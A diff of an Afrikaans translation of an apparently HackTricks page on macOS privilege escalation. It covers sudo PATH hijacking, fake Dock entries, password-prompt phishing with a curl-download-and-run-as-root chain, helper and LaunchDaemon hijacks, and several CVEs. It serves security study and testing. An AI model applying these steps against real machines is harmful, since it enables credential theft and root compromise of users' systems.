@@ -1,32 +1,32 @@
-# macOS Privilege Escalation
+# <span class="translation-source-anchor" id="macos-privilege-escalation"></span>macOS-voorregte-eskalasie
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## TCC Privilege Escalation
+## <span class="translation-source-anchor" id="tcc-privilege-escalation"></span>TCC-voorregte-eskalasie
 
-As jy hierheen gekom het op soek na TCC privilege escalation, gaan na:
+As jy hierheen gekom het op soek na TCC-voorregte-eskalasie, gaan na:
 
 
 {{#ref}}
 macos-security-protections/macos-tcc/
 {{#endref}}
 
-## Linux Privesc
+## <span class="translation-source-anchor" id="linux-privesc"></span>Linux-voorregte-eskalasie
 
-Baie privilege-escalation-tegnieke wat Linux- of ander Unix-agtige stelsels raak, is ook op macOS van toepassing. Sien:
+Baie tegnieke vir voorregte-eskalasie wat Linux of ander Unix-agtige stelsels raak, is ook op macOS van toepassing. Sien:
 
 
 {{#ref}}
 ../../linux-hardening/linux-basics/linux-privilege-escalation/README.md
 {{#endref}}
 
-## Gebruikersinteraksie
+## <span class="translation-source-anchor" id="user-interaction"></span>Gebruikersinteraksie
 
-### Sudo Hijacking
+### <span class="translation-source-anchor" id="sudo-hijacking"></span>Sudo-kaping
 
-Jy kan die oorspronklike [Sudo Hijacking-tegniek in die Linux Privilege Escalation-plasing vind](../../linux-hardening/linux-basics/linux-privilege-escalation/index.html#sudo-hijacking).
+Jy kan die oorspronklike [Sudo-kaping-tegniek in die Linux-plasing oor voorregte-eskalasie vind](../../linux-hardening/linux-basics/linux-privilege-escalation/index.html#sudo-hijacking).
 
-macOS **behou** egter die gebruiker se **`PATH`** wanneer hulle **`sudo`** uitvoer. Dit beteken dat ’n ander manier om hierdie aanval uit te voer, sou wees om ander binaries te **hijack** wat die slagoffer steeds uitvoer wanneer hulle **sudo gebruik:**
+macOS **behou** egter die gebruiker se **`PATH`** wanneer hy **`sudo`** uitvoer. Dit beteken dat ’n ander manier om hierdie aanval uit te voer, sou wees om **ander binaries te kaap** wat die slagoffer steeds uitvoer wanneer hy **sudo gebruik:**
 
 ```bash
 # Let's hijack ls in /opt/homebrew/bin, as this is usually already in the users PATH
@@ -43,20 +43,20 @@ chmod +x /opt/homebrew/bin/ls
 sudo ls
 ```
 
-Let daarop dat 'n gebruiker wat die terminal gebruik heel waarskynlik **Homebrew geïnstalleer** sal hê. Dit is dus moontlik om binaries in **`/opt/homebrew/bin`** te kaap.
+Let daarop dat ’n gebruiker wat die terminaal gebruik, heel waarskynlik **Homebrew geïnstalleer** het. Dit is dus moontlik om binaries in **`/opt/homebrew/bin`** te kaap.
 
-### Dock-voorplanting
+### <span class="translation-source-anchor" id="dock-impersonation"></span>Nabootsing van die Dock
 
-Met behulp van 'n bietjie **social engineering** kan jy byvoorbeeld **Google Chrome** in die dock **voorgee** en eintlik jou eie script uitvoer:
+Met ’n bietjie **sosiale manipulasie** kan jy byvoorbeeld **jou as Google Chrome voordoen** in die Dock en in werklikheid jou eie skrip uitvoer:
 
 {{#tabs}}
 {{#tab name="Chrome Impersonation"}}
-'n Paar voorstelle:
+Enkele voorstelle:
 
-- Kyk in die Dock of daar Chrome is, en indien wel, **verwyder** daardie item en **voeg die** **vals** **Chrome-item op dieselfde posisie** in die Dock-skikking **by**.
+- Kyk of daar ’n Chrome-ikoon in die Dock is, en indien wel, **verwyder** daardie inskrywing en **voeg** die **vals** **Chrome-inskrywing op dieselfde posisie** in die Dock-skikking by.
 
 <details>
-<summary>Chrome Dock-voorplantingsscript</summary>
+<summary>Skrip vir nabootsing van Chrome in die Dock</summary>
 
 ```bash
 #!/bin/sh
@@ -135,14 +135,14 @@ killall Dock
 {{#tab name="Finder Impersonation"}}
 Enkele voorstelle:
 
-- Jy **kan Finder nie uit die Dock verwyder nie**, so as jy dit by die Dock gaan voeg, kan jy die vals Finder net langs die regte een plaas. Hiervoor moet jy **die vals Finder-inskrywing aan die begin van die Dock-skikking voeg**.
-- Nog ’n opsie is om dit nie in die Dock te plaas nie, maar dit net oop te maak; “Finder wat Finder vra om beheer te neem” is nie so vreemd nie.
-- Nog ’n opsie om **sonder ’n wagwoord na root te eskaleer** en ’n aaklige dialoogkassie te vermy, is om Finder werklik vir die wagwoord te laat vra om ’n bevoorregte handeling uit te voer:
-  - Vra Finder om ’n nuwe **`sudo`**-lêer na **`/etc/pam.d`** te kopieer (Die versoek om die wagwoord sal aandui dat “Finder sudo wil kopieer”)
-  - Vra Finder om ’n nuwe **Authorization Plugin** te kopieer (Jy kan die lêernaam beheer sodat die versoek om die wagwoord sal aandui dat “Finder Finder.bundle wil kopieer”)
+- Jy **kan Finder nie uit die Dock verwyder nie**, dus kan jy, as jy dit by die Dock gaan voeg, die vals Finder net langs die regte een plaas. Hiervoor moet jy **die vals Finder-inskrywing aan die begin van die Dock-skikking byvoeg**.
+- Nog ’n opsie is om dit nie in die Dock te plaas nie, maar dit bloot oop te maak; “Finder vra om Finder te beheer” is nie so vreemd nie.
+- Nog ’n opsie om **sonder om te vra na root te eskaleer** en sonder ’n aaklige dialoogvenster om die wagwoord te vra, is om Finder werklik die wagwoord te laat vra om ’n bevoorregte handeling uit te voer:
+  - Vra Finder om ’n nuwe **`/etc/pam.d`** -lêer na **`sudo`** te kopieer (Die wagwoordversoek sal aandui dat “Finder sudo wil kopieer”)
+  - Vra Finder om ’n nuwe **magtigingsinprop** te kopieer (Jy kan die lêernaam beheer sodat die wagwoordversoek sal aandui dat “Finder Finder.bundle wil kopieer”)
 
 <details>
-<summary>Finder Dock-impersonation script</summary>
+<summary>Skrip vir nabootsing van Finder in die Dock</summary>
 
 ```bash
 #!/bin/sh
@@ -219,13 +219,13 @@ killall Dock
 {{#endtab}}
 {{#endtabs}}
 
-### Wagwoordprompt-phishing + sudo-hergebruik
+### <span class="translation-source-anchor" id="password-prompt-phishing--sudo-reuse"></span>Wagwoordversoek-uitvissing + hergebruik van sudo
 
-Wanware misbruik dikwels gebruikersinteraksie om ’n **wagwoord vas te vang waarmee sudo gebruik kan word** en dit programmaties te hergebruik. ’n Algemene verloop:
+Wanware misbruik dikwels gebruikersinteraksie om ’n **wagwoord met sudo-regte te bekom** en dit programmaties te hergebruik. ’n Algemene verloop:
 
 1. Identifiseer die aangemelde gebruiker met `whoami`.
-2. **Herhaal wagwoordprompts** totdat `dscl . -authonly "$user" "$pw"` suksesvol terugkeer.
-3. Kas die aanmeldbesonderheid (bv. `/tmp/.pass`) en voer bevoorregte aksies uit met `sudo -S` (wagwoord via stdin).
+2. **Herhaal wagwoordaanwysings** totdat `dscl . -authonly "$user" "$pw"` sukses aandui.
+3. Stoor die aanmeldbesonderheid in die kas (bv. `/tmp/.pass`) en voer bevoorregte aksies uit met `sudo -S` (wagwoord oor stdin).
 
 Voorbeeld van ’n minimale ketting:
 
@@ -240,19 +240,19 @@ curl -o /tmp/update https://example.com/update
 printf '%s\n' "$pw" | sudo -S xattr -c /tmp/update && chmod +x /tmp/update && /tmp/update
 ```
 
-Die gesteelde wagwoord kan dan hergebruik word om Gatekeeper-quarantine met `xattr -c` **te clear**, LaunchDaemons of ander bevoorregte lêers te kopieer, en bykomende fases nie-interaktief uit te voer.<sup>[[1]](#references)</sup>
+Die gesteelde wagwoord kan dan hergebruik word om **Gatekeeper-kwarantyn met `xattr -c` op te hef**, LaunchDaemons of ander bevoorregte lêers te kopieer, en bykomende stadiums sonder interaksie uit te voer.<sup>[[1]](#references)</sup>
 
-#### Valideer vasgevangde wagwoorde deur PAM
+#### <span class="translation-source-anchor" id="validating-captured-passwords-through-pam"></span>Valideer vasgelegde wagwoorde deur PAM
 
-’n Veiligteksaanwysing wat inheems lyk, kan ’n kandidaat-rekeningwagwoord insamel en dit in die proses deur PAM valideer, eerder as om `dscl`, `security` of `osascript` te begin. Die oproeper begin ’n PAM-transaksie met `pam_start`, verskaf die kandidaat deur ’n gesprekterugroeping, roep `pam_authenticate` aan en sluit die transaksie met `pam_end`. ’n Mislukte kontrole kan terugkeer na die wagwoordveld; ’n suksesvolle kontrole bevestig die wagwoord sonder om ’n aparte verifikasieproses te begin. PAM-verifikasie alleen **verhoog nie** die oproeper se voorregte of magtig bevoorregte bewerkings nie.<sup>[[9]](#references)[[10]](#references)</sup>
+’n Sekuriteitsprompt met ’n inheemse voorkoms kan ’n kandidaatwagwoord vir die rekening insamel en dit binne die proses deur PAM valideer, in plaas daarvan om `dscl`, `security` of `osascript` te begin. Die oproeper begin ’n PAM-transaksie met `pam_start`, verskaf die kandidaatwagwoord deur ’n gesprekterugroeping, roep `pam_authenticate` aan en sluit die transaksie met `pam_end`. ’n Mislukte kontrole kan terugkeer na die wagwoordveld; ’n suksesvolle kontrole bevestig die wagwoord sonder om ’n aparte verifikasieproses te begin. PAM-verifikasie alleen **verleen nie** verhoogde regte aan die oproeper of magtig bevoorregte bewerkings nie.<sup>[[9]](#references)[[10]](#references)</sup>
 
-As die aanmeld- en Sleutelhouer-wagwoorde ooreenstem, kan die vasgevangde wagwoord ook bruikbaar wees vir bewerkings wat die huidige Sleutelhouer-wagwoord vereis; sien [Sleutelhouer-ACL- en partisielysbeperkings](../macos-red-teaming/macos-keychain.md).<sup>[[10]](#references)</sup>
+As die aanmeld- en Sleutelhanger-wagwoorde ooreenstem, kan die vasgelegde wagwoord ook bruikbaar wees vir bewerkings wat die huidige Sleutelhanger-wagwoord vereis; sien [Beperkings van Sleutelhanger-ACL’s en partisielyste](../macos-red-teaming/macos-keychain.md).<sup>[[10]](#references)</sup>
 
-## Nuwer macOS-spesifieke vektore (2023–2026)
+## <span class="translation-source-anchor" id="newer-macos-specific-vectors-20232026"></span>Nuwer macOS-spesifieke aanvalsvectors (2023–2026)
 
-### Verouderde `AuthorizationExecuteWithPrivileges` is steeds bruikbaar
+### <span class="translation-source-anchor" id="deprecated-authorizationexecutewithprivileges-still-usable"></span>Verouderde `AuthorizationExecuteWithPrivileges` is steeds bruikbaar
 
-`AuthorizationExecuteWithPrivileges` is in 10.7 verouderd verklaar, maar **werk steeds op Sonoma/Sequoia**. Baie kommersiële opdateerders roep `/usr/libexec/security_authtrampoline` met ’n onbetroubare pad aan. As die teikenbinêr deur die gebruiker geskryf kan word, kan jy ’n trojaan plant en die wettige aanwysing benut:
+`AuthorizationExecuteWithPrivileges` is in 10.7 verouderd verklaar, maar **werk steeds op Sonoma/Sequoia**. Baie kommersiële bywerkingsprogramme roep `/usr/libexec/security_authtrampoline` met ’n onbetroubare pad aan. As die teikenbinêre deur die gebruiker geskryf kan word, kan jy ’n trojaan daar plaas en die wettige prompt benut:
 
 ```bash
 # find vulnerable helper calls
@@ -264,14 +264,14 @@ chmod +x /Users/me/Library/Application\ Support/Target/helper
 # when the app updates, the root prompt spawns your payload
 ```
 
-Kombineer met die **masquerading-truuks hierbo** om ’n geloofwaardige wagwoorddialoog te vertoon.
+Kombineer dit met die **bogenoemde nabootsingstruuks** om ’n geloofwaardige wagwoorddialoog te vertoon.
 
 
-### Triage van geprivilegieerde helpers / XPC
+### <span class="translation-source-anchor" id="privileged-helper--xpc-triage"></span>Triage van bevoorregte hulpprogramme / XPC
 
-Baie moderne macOS-privescs van derde partye volg dieselfde patroon: ’n **root LaunchDaemon** stel ’n **Mach/XPC service** vanaf **`/Library/PrivilegedHelperTools`** beskikbaar, waarna die helper óf **nie die kliënt valideer nie**, dit **te laat** valideer (PID race), óf ’n **root method** blootstel wat ’n **user-controlled path/script** gebruik. Dit is die foutklas agter baie onlangse helper-foute in VPN-kliënte, game launchers en updaters.<sup>[[2]](#references)</sup>
+Baie moderne derdeparty-macOS-privescs volg dieselfde patroon: ’n **LaunchDaemon met wortelregte** stel ’n **Mach/XPC-diens** vanuit **`/Library/PrivilegedHelperTools`** beskikbaar, waarna die hulpprogram óf **nie die kliënt valideer nie**, dit **te laat** valideer (PID-wedlooptoestand), of ’n **wortelmetode** beskikbaar stel wat ’n **pad/skrip onder gebruikersbeheer** gebruik. Dit is die soort fout wat agter baie onlangse foute in hulpprogramme vir VPN-kliënte, speletjielanseerders en bywerkingsprogramme lê.<sup>[[2]](#references)</sup>
 
-Vinnige triage-kontrolelys:
+Vinnige kontrolelys vir aanvanklike triage:
 
 ```bash
 ls -l /Library/PrivilegedHelperTools /Library/LaunchDaemons
@@ -283,19 +283,19 @@ for f in /Library/PrivilegedHelperTools/*; do
 done
 ```
 
-Gee veral aandag aan helpers wat:
+Let veral op hulpprogramme wat:
 
-- aanhou om versoeke te aanvaar **ná verwydering** omdat die taak in `launchd` gelaai gebly het
-- skrifte uitvoer of konfigurasie lees vanaf **`/Applications/...`** of ander paaie wat deur nie-root-gebruikers geskryf kan word
-- op **PID-gebaseerde** of **slegs-bundle-id**-peervalidering staatmaak wat met 'n race condition uitgebuit kan word
+- versoeke **ná deïnstallering** bly aanvaar omdat die taak steeds in `launchd` gelaai is
+- skripte uitvoer of konfigurasie lees vanaf **`/Applications/...`** of ander paaie wat deur nie-wortelgebruikers geskryf kan word
+- vertrou op **PID-gebaseerde** of **slegs-bundel-ID** -eweknievalidering wat vatbaar vir wedrenne kan wees
 
-Vir meer besonderhede oor helper-magtigingsfoute, kyk na [hierdie bladsy](macos-proces-abuse/macos-ipc-inter-process-communication/macos-xpc/macos-xpc-authorization.md).
+Vir meer besonderhede oor foute in hulpverlenigingsmagtiging, kyk na [hierdie bladsy](macos-proces-abuse/macos-ipc-inter-process-communication/macos-xpc/macos-xpc-authorization.md).
 
-### PackageKit-omgewingsoorerwing vir skrifte (CVE-2024-27822)
+### <span class="translation-source-anchor" id="packagekit-script-environment-inheritance-cve-2024-27822"></span>Oorerwing van PackageKit-skripomgewings (CVE-2024-27822)
 
-Totdat Apple dit in **Sonoma 14.5**, **Ventura 13.6.7** en **Monterey 12.7.5** reggestel het, kon gebruiker-geïnisieerde installasies via **`Installer.app`** / **`PackageKit.framework`** **PKG-skrifte as root binne die huidige gebruiker se omgewing uitvoer**. Dit beteken dat 'n pakket wat **`#!/bin/zsh`** gebruik, die aanvaller se **`~/.zshenv`** sou laai en dit as **root** uitvoer wanneer die slagoffer die pakket installeer.<sup>[[3]](#references)</sup>
+Totdat Apple dit in **Sonoma 14.5**, **Ventura 13.6.7** en **Monterey 12.7.5** reggestel het, kon installasies wat deur die gebruiker begin is via **`Installer.app`** / **`PackageKit.framework`** **PKG-skripte as root binne die huidige gebruiker se omgewing uitvoer**. Dit beteken dat ’n pakket wat **`#!/bin/zsh`** gebruik, die aanvaller se **`~/.zshenv`** sou laai en dit as **root** uitvoer wanneer die slagoffer die pakket installeer.<sup>[[3]](#references)</sup>
 
-Dit is veral interessant as 'n **logic bomb**: jy het net 'n vastrapplek in die gebruiker se rekening en 'n skryfbare dopopstartlêer nodig, waarna jy wag totdat die gebruiker enige kwesbare **zsh-gebaseerde** installeerder uitvoer. Dit geld oor die algemeen **nie** vir **MDM/Munki**-ontplooiings nie, omdat dié binne die root-gebruiker se omgewing loop.<sup>[[3]](#references)</sup>
+Dit is veral interessant as ’n **logikabom**: jy het net ’n vastrapplek in die gebruiker se rekening en ’n skryfbare dopbeginglêer nodig; daarna wag jy dat die gebruiker enige kwesbare **zsh-gebaseerde** installeerder uitvoer. Dit is oor die algemeen **nie** van toepassing op **MDM/Munki** -ontplooiings nie, omdat hulle binne die root-gebruiker se omgewing loop.<sup>[[3]](#references)</sup>
 
 ```bash
 # inspect a vendor pkg for shell-based install scripts
@@ -307,18 +307,18 @@ rg -n '^#!/bin/(zsh|bash)' /tmp/target-pkg
 echo 'id > /tmp/pkg-root' >> ~/.zshenv
 ```
 
-As jy die Installer-spesifieke misbruikscenario's dieper wil ondersoek, kyk ook na [hierdie bladsy](macos-files-folders-and-binaries/macos-installers-abuse.md).
+As jy dieper wil delf in misbruik wat spesifiek op installeerders gerig is, kyk ook na [hierdie bladsy](macos-files-folders-and-binaries/macos-installers-abuse.md).
 
-### Installer-bestemmingsbotsing via `.localized`
+### <span class="translation-source-anchor" id="installer-destination-collision-via-localized"></span>Botsing van installeerderbestemmings via `.localized`
 
-Sommige derdeparty-installers registreer 'n root LaunchDaemon waarvan die uitvoerbare lêer met 'n vaste pad binne `/Applications/Target.app` verwys word. As 'n aanvaller daardie bundel eerste met 'n **ander bundle identifier** kan skep, kan Installer die lokmiddel behou en die werklike app by `/Applications/Target.localized/Target.app` plaas. Die daemon verwys steeds na die oorspronklike pad. Daarom kan 'n aanvallerbeheerde uitvoerbare lêer binne die lokmiddelbundel later as root loop.<sup>[[8]](#references)</sup>
+Sommige derdeparty-installeerders registreer ’n root-LaunchDaemon waarvan die uitvoerbare lêer met ’n vaste pad binne `/Applications/Target.app` aangedui word. As ’n aanvaller daardie bundel eerste met ’n **ander bundelidentifiseerder** kan skep, kan Installer die lokmiddel behou en die werklike toepassing by `/Applications/Target.localized/Target.app` plaas. Die daemon verwys steeds na die oorspronklike pad. Gevolglik kan ’n aanvallerbeheerde uitvoerbare lêer binne die lokmiddelbundel later as root loop.<sup>[[8]](#references)</sup>
 
 Die belangrike voorvereistes is:<sup>[[8]](#references)</sup>
 
 1. Die aanvaller kan die verwagte toepassingpad skep of beheer.
 2. Die pakket verwyder nie die botsende bundel nie.
-3. Die geprivilegieerde taak gebruik 'n hardgekodeerde pad binne daardie bundel.
-4. Die gebruiker of 'n MDM-werkvloei installeer die pakket en registreer die taak.
+3. Die bevoorregte taak gebruik ’n hardgekodeerde pad binne daardie bundel.
+4. Die gebruiker of ’n MDM-werkvloei installeer die pakket en registreer die taak.
 
 Soek na verskuifde bundels en hersien dan die LaunchDaemon-teikens met die enumerasielus in die volgende afdeling:<sup>[[8]](#references)</sup>
 
@@ -329,13 +329,13 @@ for app in /Applications/*.app; do
 done
 ```
 
-’n Veiliger installer bepaal die finale bundle-ligging en hou bevoorregte uitvoerbare lêers op ’n root-besitte plek soos `/Library/PrivilegedHelperTools`. Dit behoort ook eienaarskap en code signing te verifieer voordat dit die job registreer of begin.<sup>[[8]](#references)</sup>
+’n Veiliger installeerder bepaal die finale bundelligging en hou bevoorregte uitvoerbare lêers op ’n root-besitte plek soos `/Library/PrivilegedHelperTools`. Dit behoort ook eienaarskap en kodesignering te verifieer voordat die taak geregistreer of begin word.<sup>[[8]](#references)</sup>
 
-### Kaping van ’n skryfbare LaunchDaemon-teiken
+### <span class="translation-source-anchor" id="writable-launchdaemon-target-hijack"></span>Kaping van ’n skryfbare LaunchDaemon-teiken
 
-’n LaunchDaemon-plist kan root-besit wees terwyl sy `Program`-inskrywing of eerste `ProgramArguments`-inskrywing na ’n gebruiker-skryfbare gids wys. Gaan die **hele pad** na, nie net die uitvoerbare lêer se modus nie. As die ouergids skryfbaar is, kan ’n aanvaller ’n root-besitte uitvoerbare lêer hernoem en ’n vervanging op dieselfde pad skep. Die vervanging loop as root wanneer die job die volgende keer begin. ’n Herlaai of ’n gewone diensherbegin is genoeg. Die aanvaller het nie toestemming nodig om `launchctl bootstrap` in die system-domein uit te voer nie.<sup>[[7]](#references)</sup>
+’n LaunchDaemon-plist kan root-besit wees terwyl sy `Program`- of eerste `ProgramArguments`-inskrywing na ’n skryfbare gebruikersgids verwys. Gaan die **hele pad** na, nie net die uitvoerbare-lêermodus nie. As die ouergids skryfbaar is, kan ’n aanvaller ’n root-besitte uitvoerbare lêer hernoem en ’n plaasvervanger by dieselfde pad skep. Die plaasvervanger loop as root die volgende keer dat die taak begin. ’n Herlaai of ’n gewone diensherbegin is genoeg. Die aanvaller het nie toestemming nodig om `launchctl bootstrap` in die stelseldomein uit te voer nie.<sup>[[7]](#references)</sup>
 
-Lys eers elke teiken en sy onmiddellike ouergids:<sup>[[7]](#references)</sup>
+Tel eers elke teiken en sy onmiddellike ouer op:<sup>[[7]](#references)</sup>
 
 ```bash
 for p in /Library/LaunchDaemons/*.plist; do
@@ -348,7 +348,7 @@ for p in /Library/LaunchDaemons/*.plist; do
 done
 ```
 
-Wanneer die lêer of sy ouergids skryfbaar is, behou die oorspronklike binêre lêer en vervang die pad met ’n uitvoerbare payload. Wag dan dat die reeds gelaaide daemon herbegin.<sup>[[7]](#references)</sup>
+Wanneer die lêer of sy ouer skryfbaar is, behou die oorspronklike binêre lêer en vervang die pad met ’n uitvoerbare loonvrag. Wag dan totdat die reeds gelaaide daemon herbegin.<sup>[[7]](#references)</sup>
 
 ```bash
 target=/path/from/the/plist
@@ -357,9 +357,9 @@ cp /tmp/payload "$target"
 chmod 755 "$target"
 ```
 
-### XNU SMR credential-pointer race (CVE-2025-24118)
+### <span class="translation-source-anchor" id="xnu-smr-credential-pointer-race-cve-2025-24118"></span>XNU SMR-wedren op geloofsbriewewyser (CVE-2025-24118)
 
-Die kwesbare `kauth_cred_proc_update`-pad het `proc_ro.p_ucred` met die nie-atomiese `zalloc_ro_mut`-API bygewerk, terwyl SMR-lesers die wyser sonder ’n slot gelaai het. Die openbare sneller gebruik ’n spesiaal voorbereide setgid-binêre lêer. Een draad wissel tussen sy werklike en effektiewe groep-ID’s, terwyl ’n ander draad herhaaldelik ’n stelseloproep soos `getgid()` uitvoer.<sup>[[4]](#references)</sup>
+Die kwesbare `kauth_cred_proc_update`-pad het `proc_ro.p_ucred` met die nie-atomiese `zalloc_ro_mut`-API opgedateer terwyl SMR-lesers die wyser sonder ’n slot gelaai het. Die openbare sneller gebruik ’n spesiaal voorbereide setgid-binêre lêer. Een draad wissel tussen sy werklike en effektiewe groep-ID’s terwyl ’n ander draad herhaaldelik ’n stelseloproep soos `getgid()` uitvoer.<sup>[[4]](#references)</sup>
 
 ```c
 // Writer thread inside a setgid binary
@@ -371,35 +371,35 @@ while (1) {
 while (1) observed_gid = getgid();
 ```
 
-Behandel dit as ’n **race primitive**, nie as ’n klaargemaakte root exploit nie. Die gepubliseerde PoC demonstreer ’n gedeeltelik geskryfde credential pointer. Dit eindig dikwels in ’n kernel panic. Die navorser het die korrupsie slegs op Intel gereproduseer en nie deterministiese beheer oor die gevolglike credential object gedemonstreer nie. Apple het die opdatering in macOS 15.3 na ’n atomiese pointer exchange verander.<sup>[[4]](#references)</sup>
+Beskou dit as ’n **wedrenprimitief**, nie as ’n klaargemaakte worteluitbuiting nie. Die gepubliseerde PoC demonstreer ’n geskeurde geloofsbriewewyser. Dit eindig dikwels in ’n kernpaniek. Die navorser het die korrupsie slegs op Intel gereproduseer en nie deterministiese beheer oor die gevolglike geloofsbriewe-objek verskaf nie. Apple het die opdatering in macOS 15.3 na ’n atoomverwisseling van die wyser verander.<sup>[[4]](#references)</sup>
 
-### SIP-omseiling via Migration Assistant ("Migraine", CVE-2023-32369)
+### <span class="translation-source-anchor" id="sip-bypass-via-migration-assistant-migraine-cve-2023-32369"></span>SIP-omseiling via Migrasie-assistent ("Migraine", CVE-2023-32369)
 
-Selfs as jy reeds root het, blokkeer SIP skryfbewerkings na stelsel-liggings. Die **Migraine**-bug misbruik die Migration Assistant entitlement `com.apple.rootless.install.heritable` om ’n child process te begin wat die SIP-omseiling erf en beskermde paaie oorskryf (bv. `/System/Library/LaunchDaemons`).<sup>[[5]](#references)</sup> Die ketting:
+Selfs as jy reeds worteltoegang het, blokkeer SIP steeds skryfbewerkings na stelselplekke. Die **Migraine** -fout misbruik die Migrasie-assistent-regte `com.apple.rootless.install.heritable` om ’n kindproses te begin wat die SIP-omseiling erf en beskermde paaie oorskryf (bv. `/System/Library/LaunchDaemons`).<sup>[[5]](#references)</sup> Die ketting:
 
-1. Verkry root op ’n lopende stelsel.
-2. Aktiveer `systemmigrationd` met ’n spesiaal saamgestelde toestand om ’n aanvaller-beheerde binary uit te voer.
-3. Gebruik die geërfde entitlement om SIP-beskermde lêers te wysig; die veranderinge bly behoue selfs ná ’n herlaai.
+1. Verkry worteltoegang op ’n lewendige stelsel.
+2. Aktiveer `systemmigrationd` met vervaardigde toestand om ’n aanvallerbeheerde binêre lêer uit te voer.
+3. Gebruik die geërfde reg om SIP-beskermde lêers te wysig; die veranderinge bly behoue selfs ná ’n herlaai.
 
-### NSPredicate/XPC expression-smokkelary (CVE-2023-23530/23531-bugklas)
+### <span class="translation-source-anchor" id="nspredicatexpc-expression-smuggling-cve-2023-2353023531-bug-class"></span>NSPredicate/XPC-uitdrukkingsmokkelary (foutklas CVE-2023-23530/23531)
 
-Verskeie Apple-daemons aanvaar **NSPredicate**-objects oor XPC en valideer slegs die `expressionType`-veld, wat deur ’n aanvaller beheer kan word. Deur ’n predicate saam te stel wat arbitrêre selectors evalueer, kan jy **code execution in root/system XPC-services** verkry (bv. `coreduetd`, `contextstored`). Wanneer dit met ’n aanvanklike app sandbox escape gekombineer word, bied dit **privilege escalation sonder gebruiker-aanwysings**. Soek XPC-endpoints wat predicates deserialiseer en nie ’n robuuste visitor het nie.<sup>[[6]](#references)</sup>
+Verskeie Apple-daemons aanvaar **NSPredicate** -objekte oor XPC en bekragtig slegs die `expressionType`-veld, wat deur die aanvaller beheer word. Deur ’n predikaat saam te stel wat arbitrêre selektors evalueer, kan jy **kode-uitvoering in wortel-/stelsel-XPC-dienste** bewerkstellig (bv. `coreduetd`, `contextstored`). Wanneer dit met ’n aanvanklike ontsnapping uit die program-sandput gekombineer word, bied dit **voorregte-eskalasie sonder gebruikersaanwysings**. Soek XPC-eindpunte wat predikate deserialiseer en nie ’n robuuste besoeker het nie.<sup>[[6]](#references)</sup>
 
-## TCC - Root-privilege-escalation
+## <span class="translation-source-anchor" id="tcc---root-privilege-escalation"></span>TCC - Wortelvoorreg-eskalasie
 
-### CVE-2020-9771 - mount_apfs TCC-omseiling en privilege escalation
+### <span class="translation-source-anchor" id="cve-2020-9771---mount_apfs-tcc-bypass-and-privilege-escalation"></span>CVE-2020-9771 - mount_apfs TCC-omseiling en voorregverhoging
 
-**Enige gebruiker** (selfs onbevoorregte gebruikers) kan ’n Time Machine snapshot met `-o noowners` skep en mount, en **TOEGANG tot AL die lêers** in daardie snapshot verkry. Dit omseil die eienaarskapkontroles op die live volume. Die enigste vereiste privilege is dat die gebruikte toepassing (soos `Terminal`) **Full Disk Access** (`kTCCServiceSystemPolicyAllfiles`) moet hê.
+**Enige gebruiker** (selfs gebruikers sonder voorregte) kan ’n Time Machine-kiekie skep en koppel met `-o noowners` en **TOEGANG tot AL die lêers** van daardie kiekie verkry, wat die eienaarskapkontroles op die lewendige volume omseil. Die enigste voorreg wat nodig is, is dat die gebruikte toepassing (soos `Terminal`) **Volledige skyftoegang** (`kTCCServiceSystemPolicyAllfiles`) het.
 
-Die opdragte en volledige verduideliking is op die TCC-omseilingsbladsy:
+Die opdragte en die volledige verduideliking is op die TCC-omseilingsbladsy:
 
 {{#ref}}
 macos-security-protections/macos-tcc/macos-tcc-bypasses/README.md
 {{#endref}}
 
-## Sensitiewe inligting
+## <span class="translation-source-anchor" id="sensitive-information"></span>Sensitiewe inligting
 
-Dit kan nuttig wees om privileges te eskaleer:
+Dit kan nuttig wees om voorregte te eskaleer:
 
 
 {{#ref}}
@@ -412,13 +412,13 @@ macos-files-folders-and-binaries/macos-sensitive-locations.md
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [Pentest Partners - 2025, die jaar van die Infostealer](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
-- [2] [CVE-2024-30165: Plaaslike privilege escalation in AWS Client VPN vir macOS](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
-- [3] [CVE-2024-27822: macOS PackageKit-privilege-escalation](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
+- [1] [Pentest Partners - 2025, die jaar van die infostealer](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
+- [2] [CVE-2024-30165: AWS Client VPN vir macOS: Plaaslike voorregte-eskalasie](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
+- [3] [CVE-2024-27822: macOS PackageKit-voorregte-eskalasie](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
 - [4] [TRAVERTINE: CVE-2025-24118](https://jprx.io/cve-2025-24118/)
-- [5] [Microsoft "Migraine" SIP-omseiling (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
-- [6] [Trellix Advanced Research Center - ’n Nuwe klas privilege-escalation-bugs op macOS en iOS (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
-- [7] [LaunchDaemon-kaping: privilege escalation en persistence via onveilige vouertoestemmings](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
-- [8] [macOS LPE via die .localized-gids](https://theevilbit.github.io/posts/localized/)
-- [9] [Jamf Threat Labs - PamStealer: macOS-malware wat hom voordoen as ’n clipboard manager-app](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
-- [10] [Kaspersky Securelist - MacSync onder die mikroskoop](https://securelist.com/macsync-new-version/121383/)
+- [5] [Microsoft se "Migraine" SIP-omseiling (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
+- [6] [Trellix Advanced Research Center - ’n Nuwe klas voorregte-eskalasiefout op macOS en iOS (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
+- [7] [Kapings van LaunchDaemon: voorregte-eskalasie en volharding via onveilige vouertoestemmings](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
+- [8] [macOS-LPE via die .localized-gids](https://theevilbit.github.io/posts/localized/)
